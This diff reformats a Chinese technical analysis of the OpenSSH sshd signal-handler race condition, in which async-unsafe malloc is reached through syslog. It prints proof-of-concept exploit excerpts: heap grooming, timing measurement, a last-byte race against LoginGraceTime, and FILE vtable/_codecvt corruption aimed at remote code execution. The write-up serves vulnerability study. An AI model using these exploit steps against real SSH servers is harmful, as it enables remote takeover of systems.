@@ -22,13 +22,44 @@ header:
 在 SSHd 的 main 函数中，通过 `ssh_signal` 函数注册了对于 `SIGALRM` 信号的 handler 函数 `grace_alarm_handler`。在 SSHd 中，如果客户端在 `LoginGraceTime` （较新版本默认为 120s）时间内没有完成认证，则会产生 `SIGALRM` 信号，并异步调用 `grace_alarm_handler`。
 
 ```
-// sshd.c, line 2222ssh_signal(SIGALRM, grace_alarm_handler);--------------------------------------------------------------------------------// sshd.c, line 349/* * Signal handler for the alarm after the login grace period has expired. */static voidgrace_alarm_handler(int sig){ /*  * Try to kill any processes that we have spawned, E.g. authorized  * keys command helpers or privsep children.  */ if (getpgid(0) == getpid()) {  ssh_signal(SIGTERM, SIG_IGN);  kill(0, SIGTERM); } /* Log error and exit. */ sigdie("Timeout before authentication for %s port %d",     ssh_remote_ipaddr(the_active_state),     ssh_remote_port(the_active_state));}
+// sshd.c, line 2222
+
+ssh_signal(SIGALRM, grace_alarm_handler);
+
+--------------------------------------------------------------------------------
+
+// sshd.c, line 349
+
+/*
+ * Signal handler for the alarm after the login grace period has expired.
+ */
+static void
+grace_alarm_handler(int sig)
+{
+ /*
+  * Try to kill any processes that we have spawned, E.g. authorized
+  * keys command helpers or privsep children.
+  */
+ if (getpgid(0) == getpid()) {
+  ssh_signal(SIGTERM, SIG_IGN);
+  kill(0, SIGTERM);
+ }
+
+ /* Log error and exit. */
+ sigdie("Timeout before authentication for %s port %d",
+     ssh_remote_ipaddr(the_active_state),
+     ssh_remote_port(the_active_state));
+}
 ```
 
 这里重点关注 `sigdie`。下面是该函数的一条调用链：
 
 ```
-sigdie                  // log.h, line 96  sshsigdie             // log.c, line 450    sshlogv             // log.c, line 463      do_log            // log.c, line 336        syslog
+sigdie                  // log.h, line 96
+  sshsigdie             // log.c, line 450
+    sshlogv             // log.c, line 463
+      do_log            // log.c, line 336
+        syslog
 ```
 
 `syslog` 是 libc 实现的库函数。如果在其中调用了异步执行不安全的函数（如 `malloc` ，因为 `malloc` 进行内存分配时不会加锁），那么就有可能出现内存不安全问题。
@@ -36,7 +67,15 @@ sigdie                  // log.h, line 96  sshsigdie             // log.c, line 
 事实是，它确实调用了：
 
 ```
-syslog                        /misc/bits/syslog.h, line 28  __syslog_chk                /misc/syslog.c, line 103    __vsyslog_internal        /misc/syslog.c, line 119      __localtime64_r         /time/localtime.c, line 27        __tz_convert          /time/tzset.c, line 566          tzset_internal      /time/tzset.c, line 366            __tzfile_read     /time/tzset.c, line 100              fopen              __fread_unlocked
+syslog                        /misc/bits/syslog.h, line 28
+  __syslog_chk                /misc/syslog.c, line 103
+    __vsyslog_internal        /misc/syslog.c, line 119
+      __localtime64_r         /time/localtime.c, line 27
+        __tz_convert          /time/tzset.c, line 566
+          tzset_internal      /time/tzset.c, line 366
+            __tzfile_read     /time/tzset.c, line 100
+              fopen
+              __fread_unlocked
 ```
 
 当 `__localtime64_r` 第一次执行时，将按照上面的流程执行。可以看到，这里的 `fopen` 即为异步不安全函数调用，它的内部需要调用 `malloc` 分配一个 `FILE` 结构。在 `__fread_unlocked` 中也需要调用 `malloc` 分配一个 4KB 的读缓冲区。
@@ -92,7 +131,46 @@ Glibc 的内存分配主要通过 `_int_malloc` 函数实现，释放则主要�
 ## 3.1 堆内存布局
 
 ```
-voidprepare_heap (int sock){  // Packet a: Allocate and free tcache chunks  for (int i = 0; i < 10; i++)    {      unsigned char tcache_chunk[64];      memset (tcache_chunk, 'A', sizeof (tcache_chunk));      send_packet (sock, 5, tcache_chunk, sizeof (tcache_chunk));      // These will be freed by the server, populating tcache    }  // Packet b: Create 27 pairs of large (~8KB) and small (320B) holes  for (int i = 0; i < 27; i++)    {      // Allocate large chunk (~8KB)      unsigned char large_hole[8192];      memset (large_hole, 'B', sizeof (large_hole));      send_packet (sock, 5, large_hole, sizeof (large_hole));      // Allocate small chunk (320B)      unsigned char small_hole[320];      memset (small_hole, 'C', sizeof (small_hole));      send_packet (sock, 5, small_hole, sizeof (small_hole));    }  // Packet c: Write fake headers, footers, vtable and _codecvt pointers  for (int i = 0; i < 27; i++)    {      unsigned char fake_data[4096];      create_fake_file_structure (fake_data, sizeof (fake_data),                                  GLIBC_BASES[0]);      send_packet (sock, 5, fake_data, sizeof (fake_data));    }  // Packet d: Ensure holes are in correct malloc bins (send ~256KB string)  unsigned char large_string[MAX_PACKET_SIZE - 1];  memset (large_string, 'E', sizeof (large_string));  send_packet (sock, 5, large_string, sizeof (large_string));}
+void
+prepare_heap (int sock)
+{
+  // Packet a: Allocate and free tcache chunks
+  for (int i = 0; i < 10; i++)
+    {
+      unsigned char tcache_chunk[64];
+      memset (tcache_chunk, 'A', sizeof (tcache_chunk));
+      send_packet (sock, 5, tcache_chunk, sizeof (tcache_chunk));
+      // These will be freed by the server, populating tcache
+    }
+
+  // Packet b: Create 27 pairs of large (~8KB) and small (320B) holes
+  for (int i = 0; i < 27; i++)
+    {
+      // Allocate large chunk (~8KB)
+      unsigned char large_hole[8192];
+      memset (large_hole, 'B', sizeof (large_hole));
+      send_packet (sock, 5, large_hole, sizeof (large_hole));
+
+      // Allocate small chunk (320B)
+      unsigned char small_hole[320];
+      memset (small_hole, 'C', sizeof (small_hole));
+      send_packet (sock, 5, small_hole, sizeof (small_hole));
+    }
+
+  // Packet c: Write fake headers, footers, vtable and _codecvt pointers
+  for (int i = 0; i < 27; i++)
+    {
+      unsigned char fake_data[4096];
+      create_fake_file_structure (fake_data, sizeof (fake_data),
+                                  GLIBC_BASES[0]);
+      send_packet (sock, 5, fake_data, sizeof (fake_data));
+    }
+
+  // Packet d: Ensure holes are in correct malloc bins (send ~256KB string)
+  unsigned char large_string[MAX_PACKET_SIZE - 1];
+  memset (large_string, 'E', sizeof (large_string));
+  send_packet (sock, 5, large_string, sizeof (large_string));
+}
 ```
 
 在这里，`send_packet` 实现了一个简单的 SSH 协议数据包封装，用于发送 SSH 数据包。
@@ -107,7 +185,41 @@ voidprepare_heap (int sock){  // Packet a: Allocate and free tcache chunks  for 
 ## 3.2 服务端解析数据时间测量
 
 ```
-voidtime_final_packet (int sock, double *parsing_time){  double time_before = measure_response_time (sock, 1);  double time_after = measure_response_time (sock, 2);  *parsing_time = time_after - time_before;  printf ("Estimated parsing time: %.6f seconds\n", *parsing_time);}doublemeasure_response_time (int sock, int error_type){  ...  struct timespec start, end;  clock_gettime (CLOCK_MONOTONIC, &start);  send_packet (sock, 50, error_packet,               packet_size); // SSH_MSG_USERAUTH_REQUEST  char response[1024];  ssize_t received;  do    {      received = recv (sock, response, sizeof (response), 0);    }  while (received < 0 && (errno == EWOULDBLOCK || errno == EAGAIN));  clock_gettime (CLOCK_MONOTONIC, &end);  double elapsed      = (end.tv_sec - start.tv_sec) + (end.tv_nsec - start.tv_nsec) / 1e9;  return elapsed;}
+void
+time_final_packet (int sock, double *parsing_time)
+{
+  double time_before = measure_response_time (sock, 1);
+  double time_after = measure_response_time (sock, 2);
+  *parsing_time = time_after - time_before;
+
+  printf ("Estimated parsing time: %.6f seconds\n", *parsing_time);
+}
+
+double
+measure_response_time (int sock, int error_type)
+{
+  ...
+
+  struct timespec start, end;
+  clock_gettime (CLOCK_MONOTONIC, &start);
+
+  send_packet (sock, 50, error_packet,
+               packet_size); // SSH_MSG_USERAUTH_REQUEST
+
+  char response[1024];
+  ssize_t received;
+  do
+    {
+      received = recv (sock, response, sizeof (response), 0);
+    }
+  while (received < 0 && (errno == EWOULDBLOCK || errno == EAGAIN));
+
+  clock_gettime (CLOCK_MONOTONIC, &end);
+
+  double elapsed
+      = (end.tv_sec - start.tv_sec) + (end.tv_nsec - start.tv_nsec) / 1e9;
+  return elapsed;
+}
 ```
 
 堆内存布局完成后，POC 中通过 `time_final_packet` 来测量服务端解析客户端发送的数据的所需时间。这里测量了两次，分别代表不同错误的解析时间。两次测量对应的错误在 SSHd 中的时间差产生于是否调用了 `sshkey_from_blob`，因此将两个时间段相减即可得到函数 `sshkey_from_blob` 的执行时间。
@@ -117,13 +229,42 @@ voidtime_final_packet (int sock, double *parsing_time){  double time_before = me
 完成上述操作之后，客户端还需要发送最后一个超大的 SSH 报文。该报文是算法协商报文，长度为 SSH 协议允许的最大长度。由于 SSH 报文前面带有长度字段，因此一个 SSH 报文允许被包装在多个 TCP 报文中传输。在下面的代码中，POC 直接发送最后一个报文，但故意少发送 1 个字节，让服务端一直等待最后 1 个字节的到来：
 
 ```
-intattempt_race_condition (int sock, double parsing_time, uint64_t glibc_base){  unsigned char final_packet[MAX_PACKET_SIZE];  create_public_key_packet (final_packet, sizeof (final_packet), glibc_base);  // Send all but the last byte  if (send (sock, final_packet, sizeof (final_packet) - 1, 0) < 0)    {      perror ("send final packet");      return 0;    }
+int
+attempt_race_condition (int sock, double parsing_time, uint64_t glibc_base)
+{
+  unsigned char final_packet[MAX_PACKET_SIZE];
+  create_public_key_packet (final_packet, sizeof (final_packet), glibc_base);
+
+  // Send all but the last byte
+  if (send (sock, final_packet, sizeof (final_packet) - 1, 0) < 0)
+    {
+      perror ("send final packet");
+      return 0;
+    }
 ```
 
 随后，进行计时，准备好在即将超时的瞬间发送最后 1 个字节：
 
 ```
-  // Precise timing for last byte  struct timespec start, current;  clock_gettime (CLOCK_MONOTONIC, &start);  while (1)    {      clock_gettime (CLOCK_MONOTONIC, &current);      double elapsed = (current.tv_sec - start.tv_sec)                       + (current.tv_nsec - start.tv_nsec) / 1e9;      if (elapsed >= (LOGIN_GRACE_TIME - parsing_time - 0.001))        { // 1ms before SIGALRM          if (send (sock, &final_packet[sizeof (final_packet) - 1], 1, 0) < 0)            {              perror ("send last byte");              return 0;            }          break;        }    }
+  // Precise timing for last byte
+  struct timespec start, current;
+  clock_gettime (CLOCK_MONOTONIC, &start);
+
+  while (1)
+    {
+      clock_gettime (CLOCK_MONOTONIC, &current);
+      double elapsed = (current.tv_sec - start.tv_sec)
+                       + (current.tv_nsec - start.tv_nsec) / 1e9;
+      if (elapsed >= (LOGIN_GRACE_TIME - parsing_time - 0.001))
+        { // 1ms before SIGALRM
+          if (send (sock, &final_packet[sizeof (final_packet) - 1], 1, 0) < 0)
+            {
+              perror ("send last byte");
+              return 0;
+            }
+          break;
+        }
+    }
 ```
 
 发送最后一个字节后，服务端发现这是一个算法协商报文，因此会多次调用 `cert_parse` 函数进行解析。POC 精心构造了这个超长报文，使得 `cert_parse` 将会循环 54 次解析过程，每次解析过程都会调用一次 `malloc` 函数。POC 能够让 SSHd 以 0x4096、0x304（`FILE` 结构体的大小）、0x4096、0x304、...... 的顺序调用 `malloc` 函数分配内存，使得在后面的一段时间内，SSHd 会进行一系列的内存分配，同时由于超时，SSHd 将异步地执行另外的内存分配。在此之前，由于我们分配的 8KB、320 Bytes 内存中的任意内容均可控，因此完全可以提前在 320 byte 的 chunk 中写好伪造的 `FILE` 结构体与虚假的过大的 remainder size。这样一来，只要 `syslog` 抢在 remainder size 更新前将虚大的 remainder 分配出去，就能够使 remainder 部分覆盖 `syslog` 获取的 `FILE` 结构体。
@@ -139,25 +280,48 @@ intattempt_race_condition (int sock, double parsing_time, uint64_t glibc_base){ 
 在上一节，我们提到通过更新 remainder 的 相关字段，能够达到破坏 `FILE` 结构体的效果。具体而言，它实际上是修改了 `FILE` 结构体中的 `_vtable_offset` 字段：
 
 ```
-struct _IO_FILE{  ...  signed char _vtable_offset;  ...  /* Wide character stream stuff.  */  struct _IO_codecvt *_codecvt;    ...};
+struct _IO_FILE
+{
+  ...
+
+  signed char _vtable_offset;
+
+  ...
+
+  /* Wide character stream stuff.  */
+  struct _IO_codecvt *_codecvt;
+
+  ...
+};
 ```
 
 如果猜测 glibc 的映射基地址为 0xb7400000，那么 last remainder 的 `fd` 指针与 `bk` 指针指向 unsorted bin 后，其值应该为 0xb761d7f8（随 glibc 版本不同而不同，但高 2 字节基本都相同），反映到上面的 `FILE` 结构体中，则是将 `_vtable_offset` 修改为 `bk` 指针的第 3 个字节——0x61。
 
 ```
-// glibc 2.36, /malloc/malloc.c, line 4024  remainder_size = size - nb;  remainder = chunk_at_offset (victim, nb);  unsorted_chunks (av)->bk = unsorted_chunks (av)->fd = remainder;  av->last_remainder = remainder;  remainder->bk = remainder->fd = unsorted_chunks (av);
+// glibc 2.36, /malloc/malloc.c, line 4024
+
+  remainder_size = size - nb;
+  remainder = chunk_at_offset (victim, nb);
+  unsorted_chunks (av)->bk = unsorted_chunks (av)->fd = remainder;
+  av->last_remainder = remainder;
+  remainder->bk = remainder->fd = unsorted_chunks (av);
 ```
 
 在 glibc 中，对于文件读写等操作的相关函数是统一保存在一个个 vtable 中的，实际执行时需要首先访问 vtable，再获取其中的函数指针以调用执行。将 `_vtable_offset` 改为 0x61 后，`syslog` 的 `__fread_unlocked` 将会找到 `_IO_wfile_jumps` 这个 vtable，选择其中的 `_IO_wfile_underflow` 函数执行（正常情况下应该是执行 `_IO_file_jumps` 中的 `_IO_file_underflow`）。在 `_IO_wfile_underflow` 中，存在下面的调用链：
 
 ```
-_IO_wfile_underflow     // glibc 2.36, /libio/wfileops.c, line 110  __libio_codecvt_in    // glibc 2.36, /libio/iofwide.c, line 161    DL_CALL_FCT         // glibc 2.36, /iconv/skeleton.c, line 153
+_IO_wfile_underflow     // glibc 2.36, /libio/wfileops.c, line 110
+  __libio_codecvt_in    // glibc 2.36, /libio/iofwide.c, line 161
+    DL_CALL_FCT         // glibc 2.36, /iconv/skeleton.c, line 153
 ```
 
 需要注意的是，`fopen` 并没有对 `FILE` 结构体的 `_codecvt` 字段进行初始化，因此依然可以通过提前布置值完成对该字段的控制。
 
 ```
-struct _IO_codecvt        // glibc 2.36, /libio/libio.h, line 114  _IO_iconv_t             // glibc 2.36, /libio/libio.h, line 50    __gconv_step          // glibc 2.36, /iconv/gconv.h, line 83      __gconv_fct __fct
+struct _IO_codecvt        // glibc 2.36, /libio/libio.h, line 114
+  _IO_iconv_t             // glibc 2.36, /libio/libio.h, line 50
+    __gconv_step          // glibc 2.36, /iconv/gconv.h, line 83
+      __gconv_fct __fct
 ```
 
 从上面的结构定义层次来看，我们需要的 `__fct` 函数指针经过多层结构包装。为了让提前写入的指针能够完整地构建调用链，攻击者可以选择将 `_codecvt` 写成 glibc 的 bins 的地址，这样实际就是让 glibc 将我们释放的 chunk 的前面一小部分看做 `_IO_iconv_t` 结构，接下去如法炮制，在已经释放的 chunk 中完成精心构造，即可让代码最终执行我们伪造的 `__fct` 函数指针，完成任意代码执行。
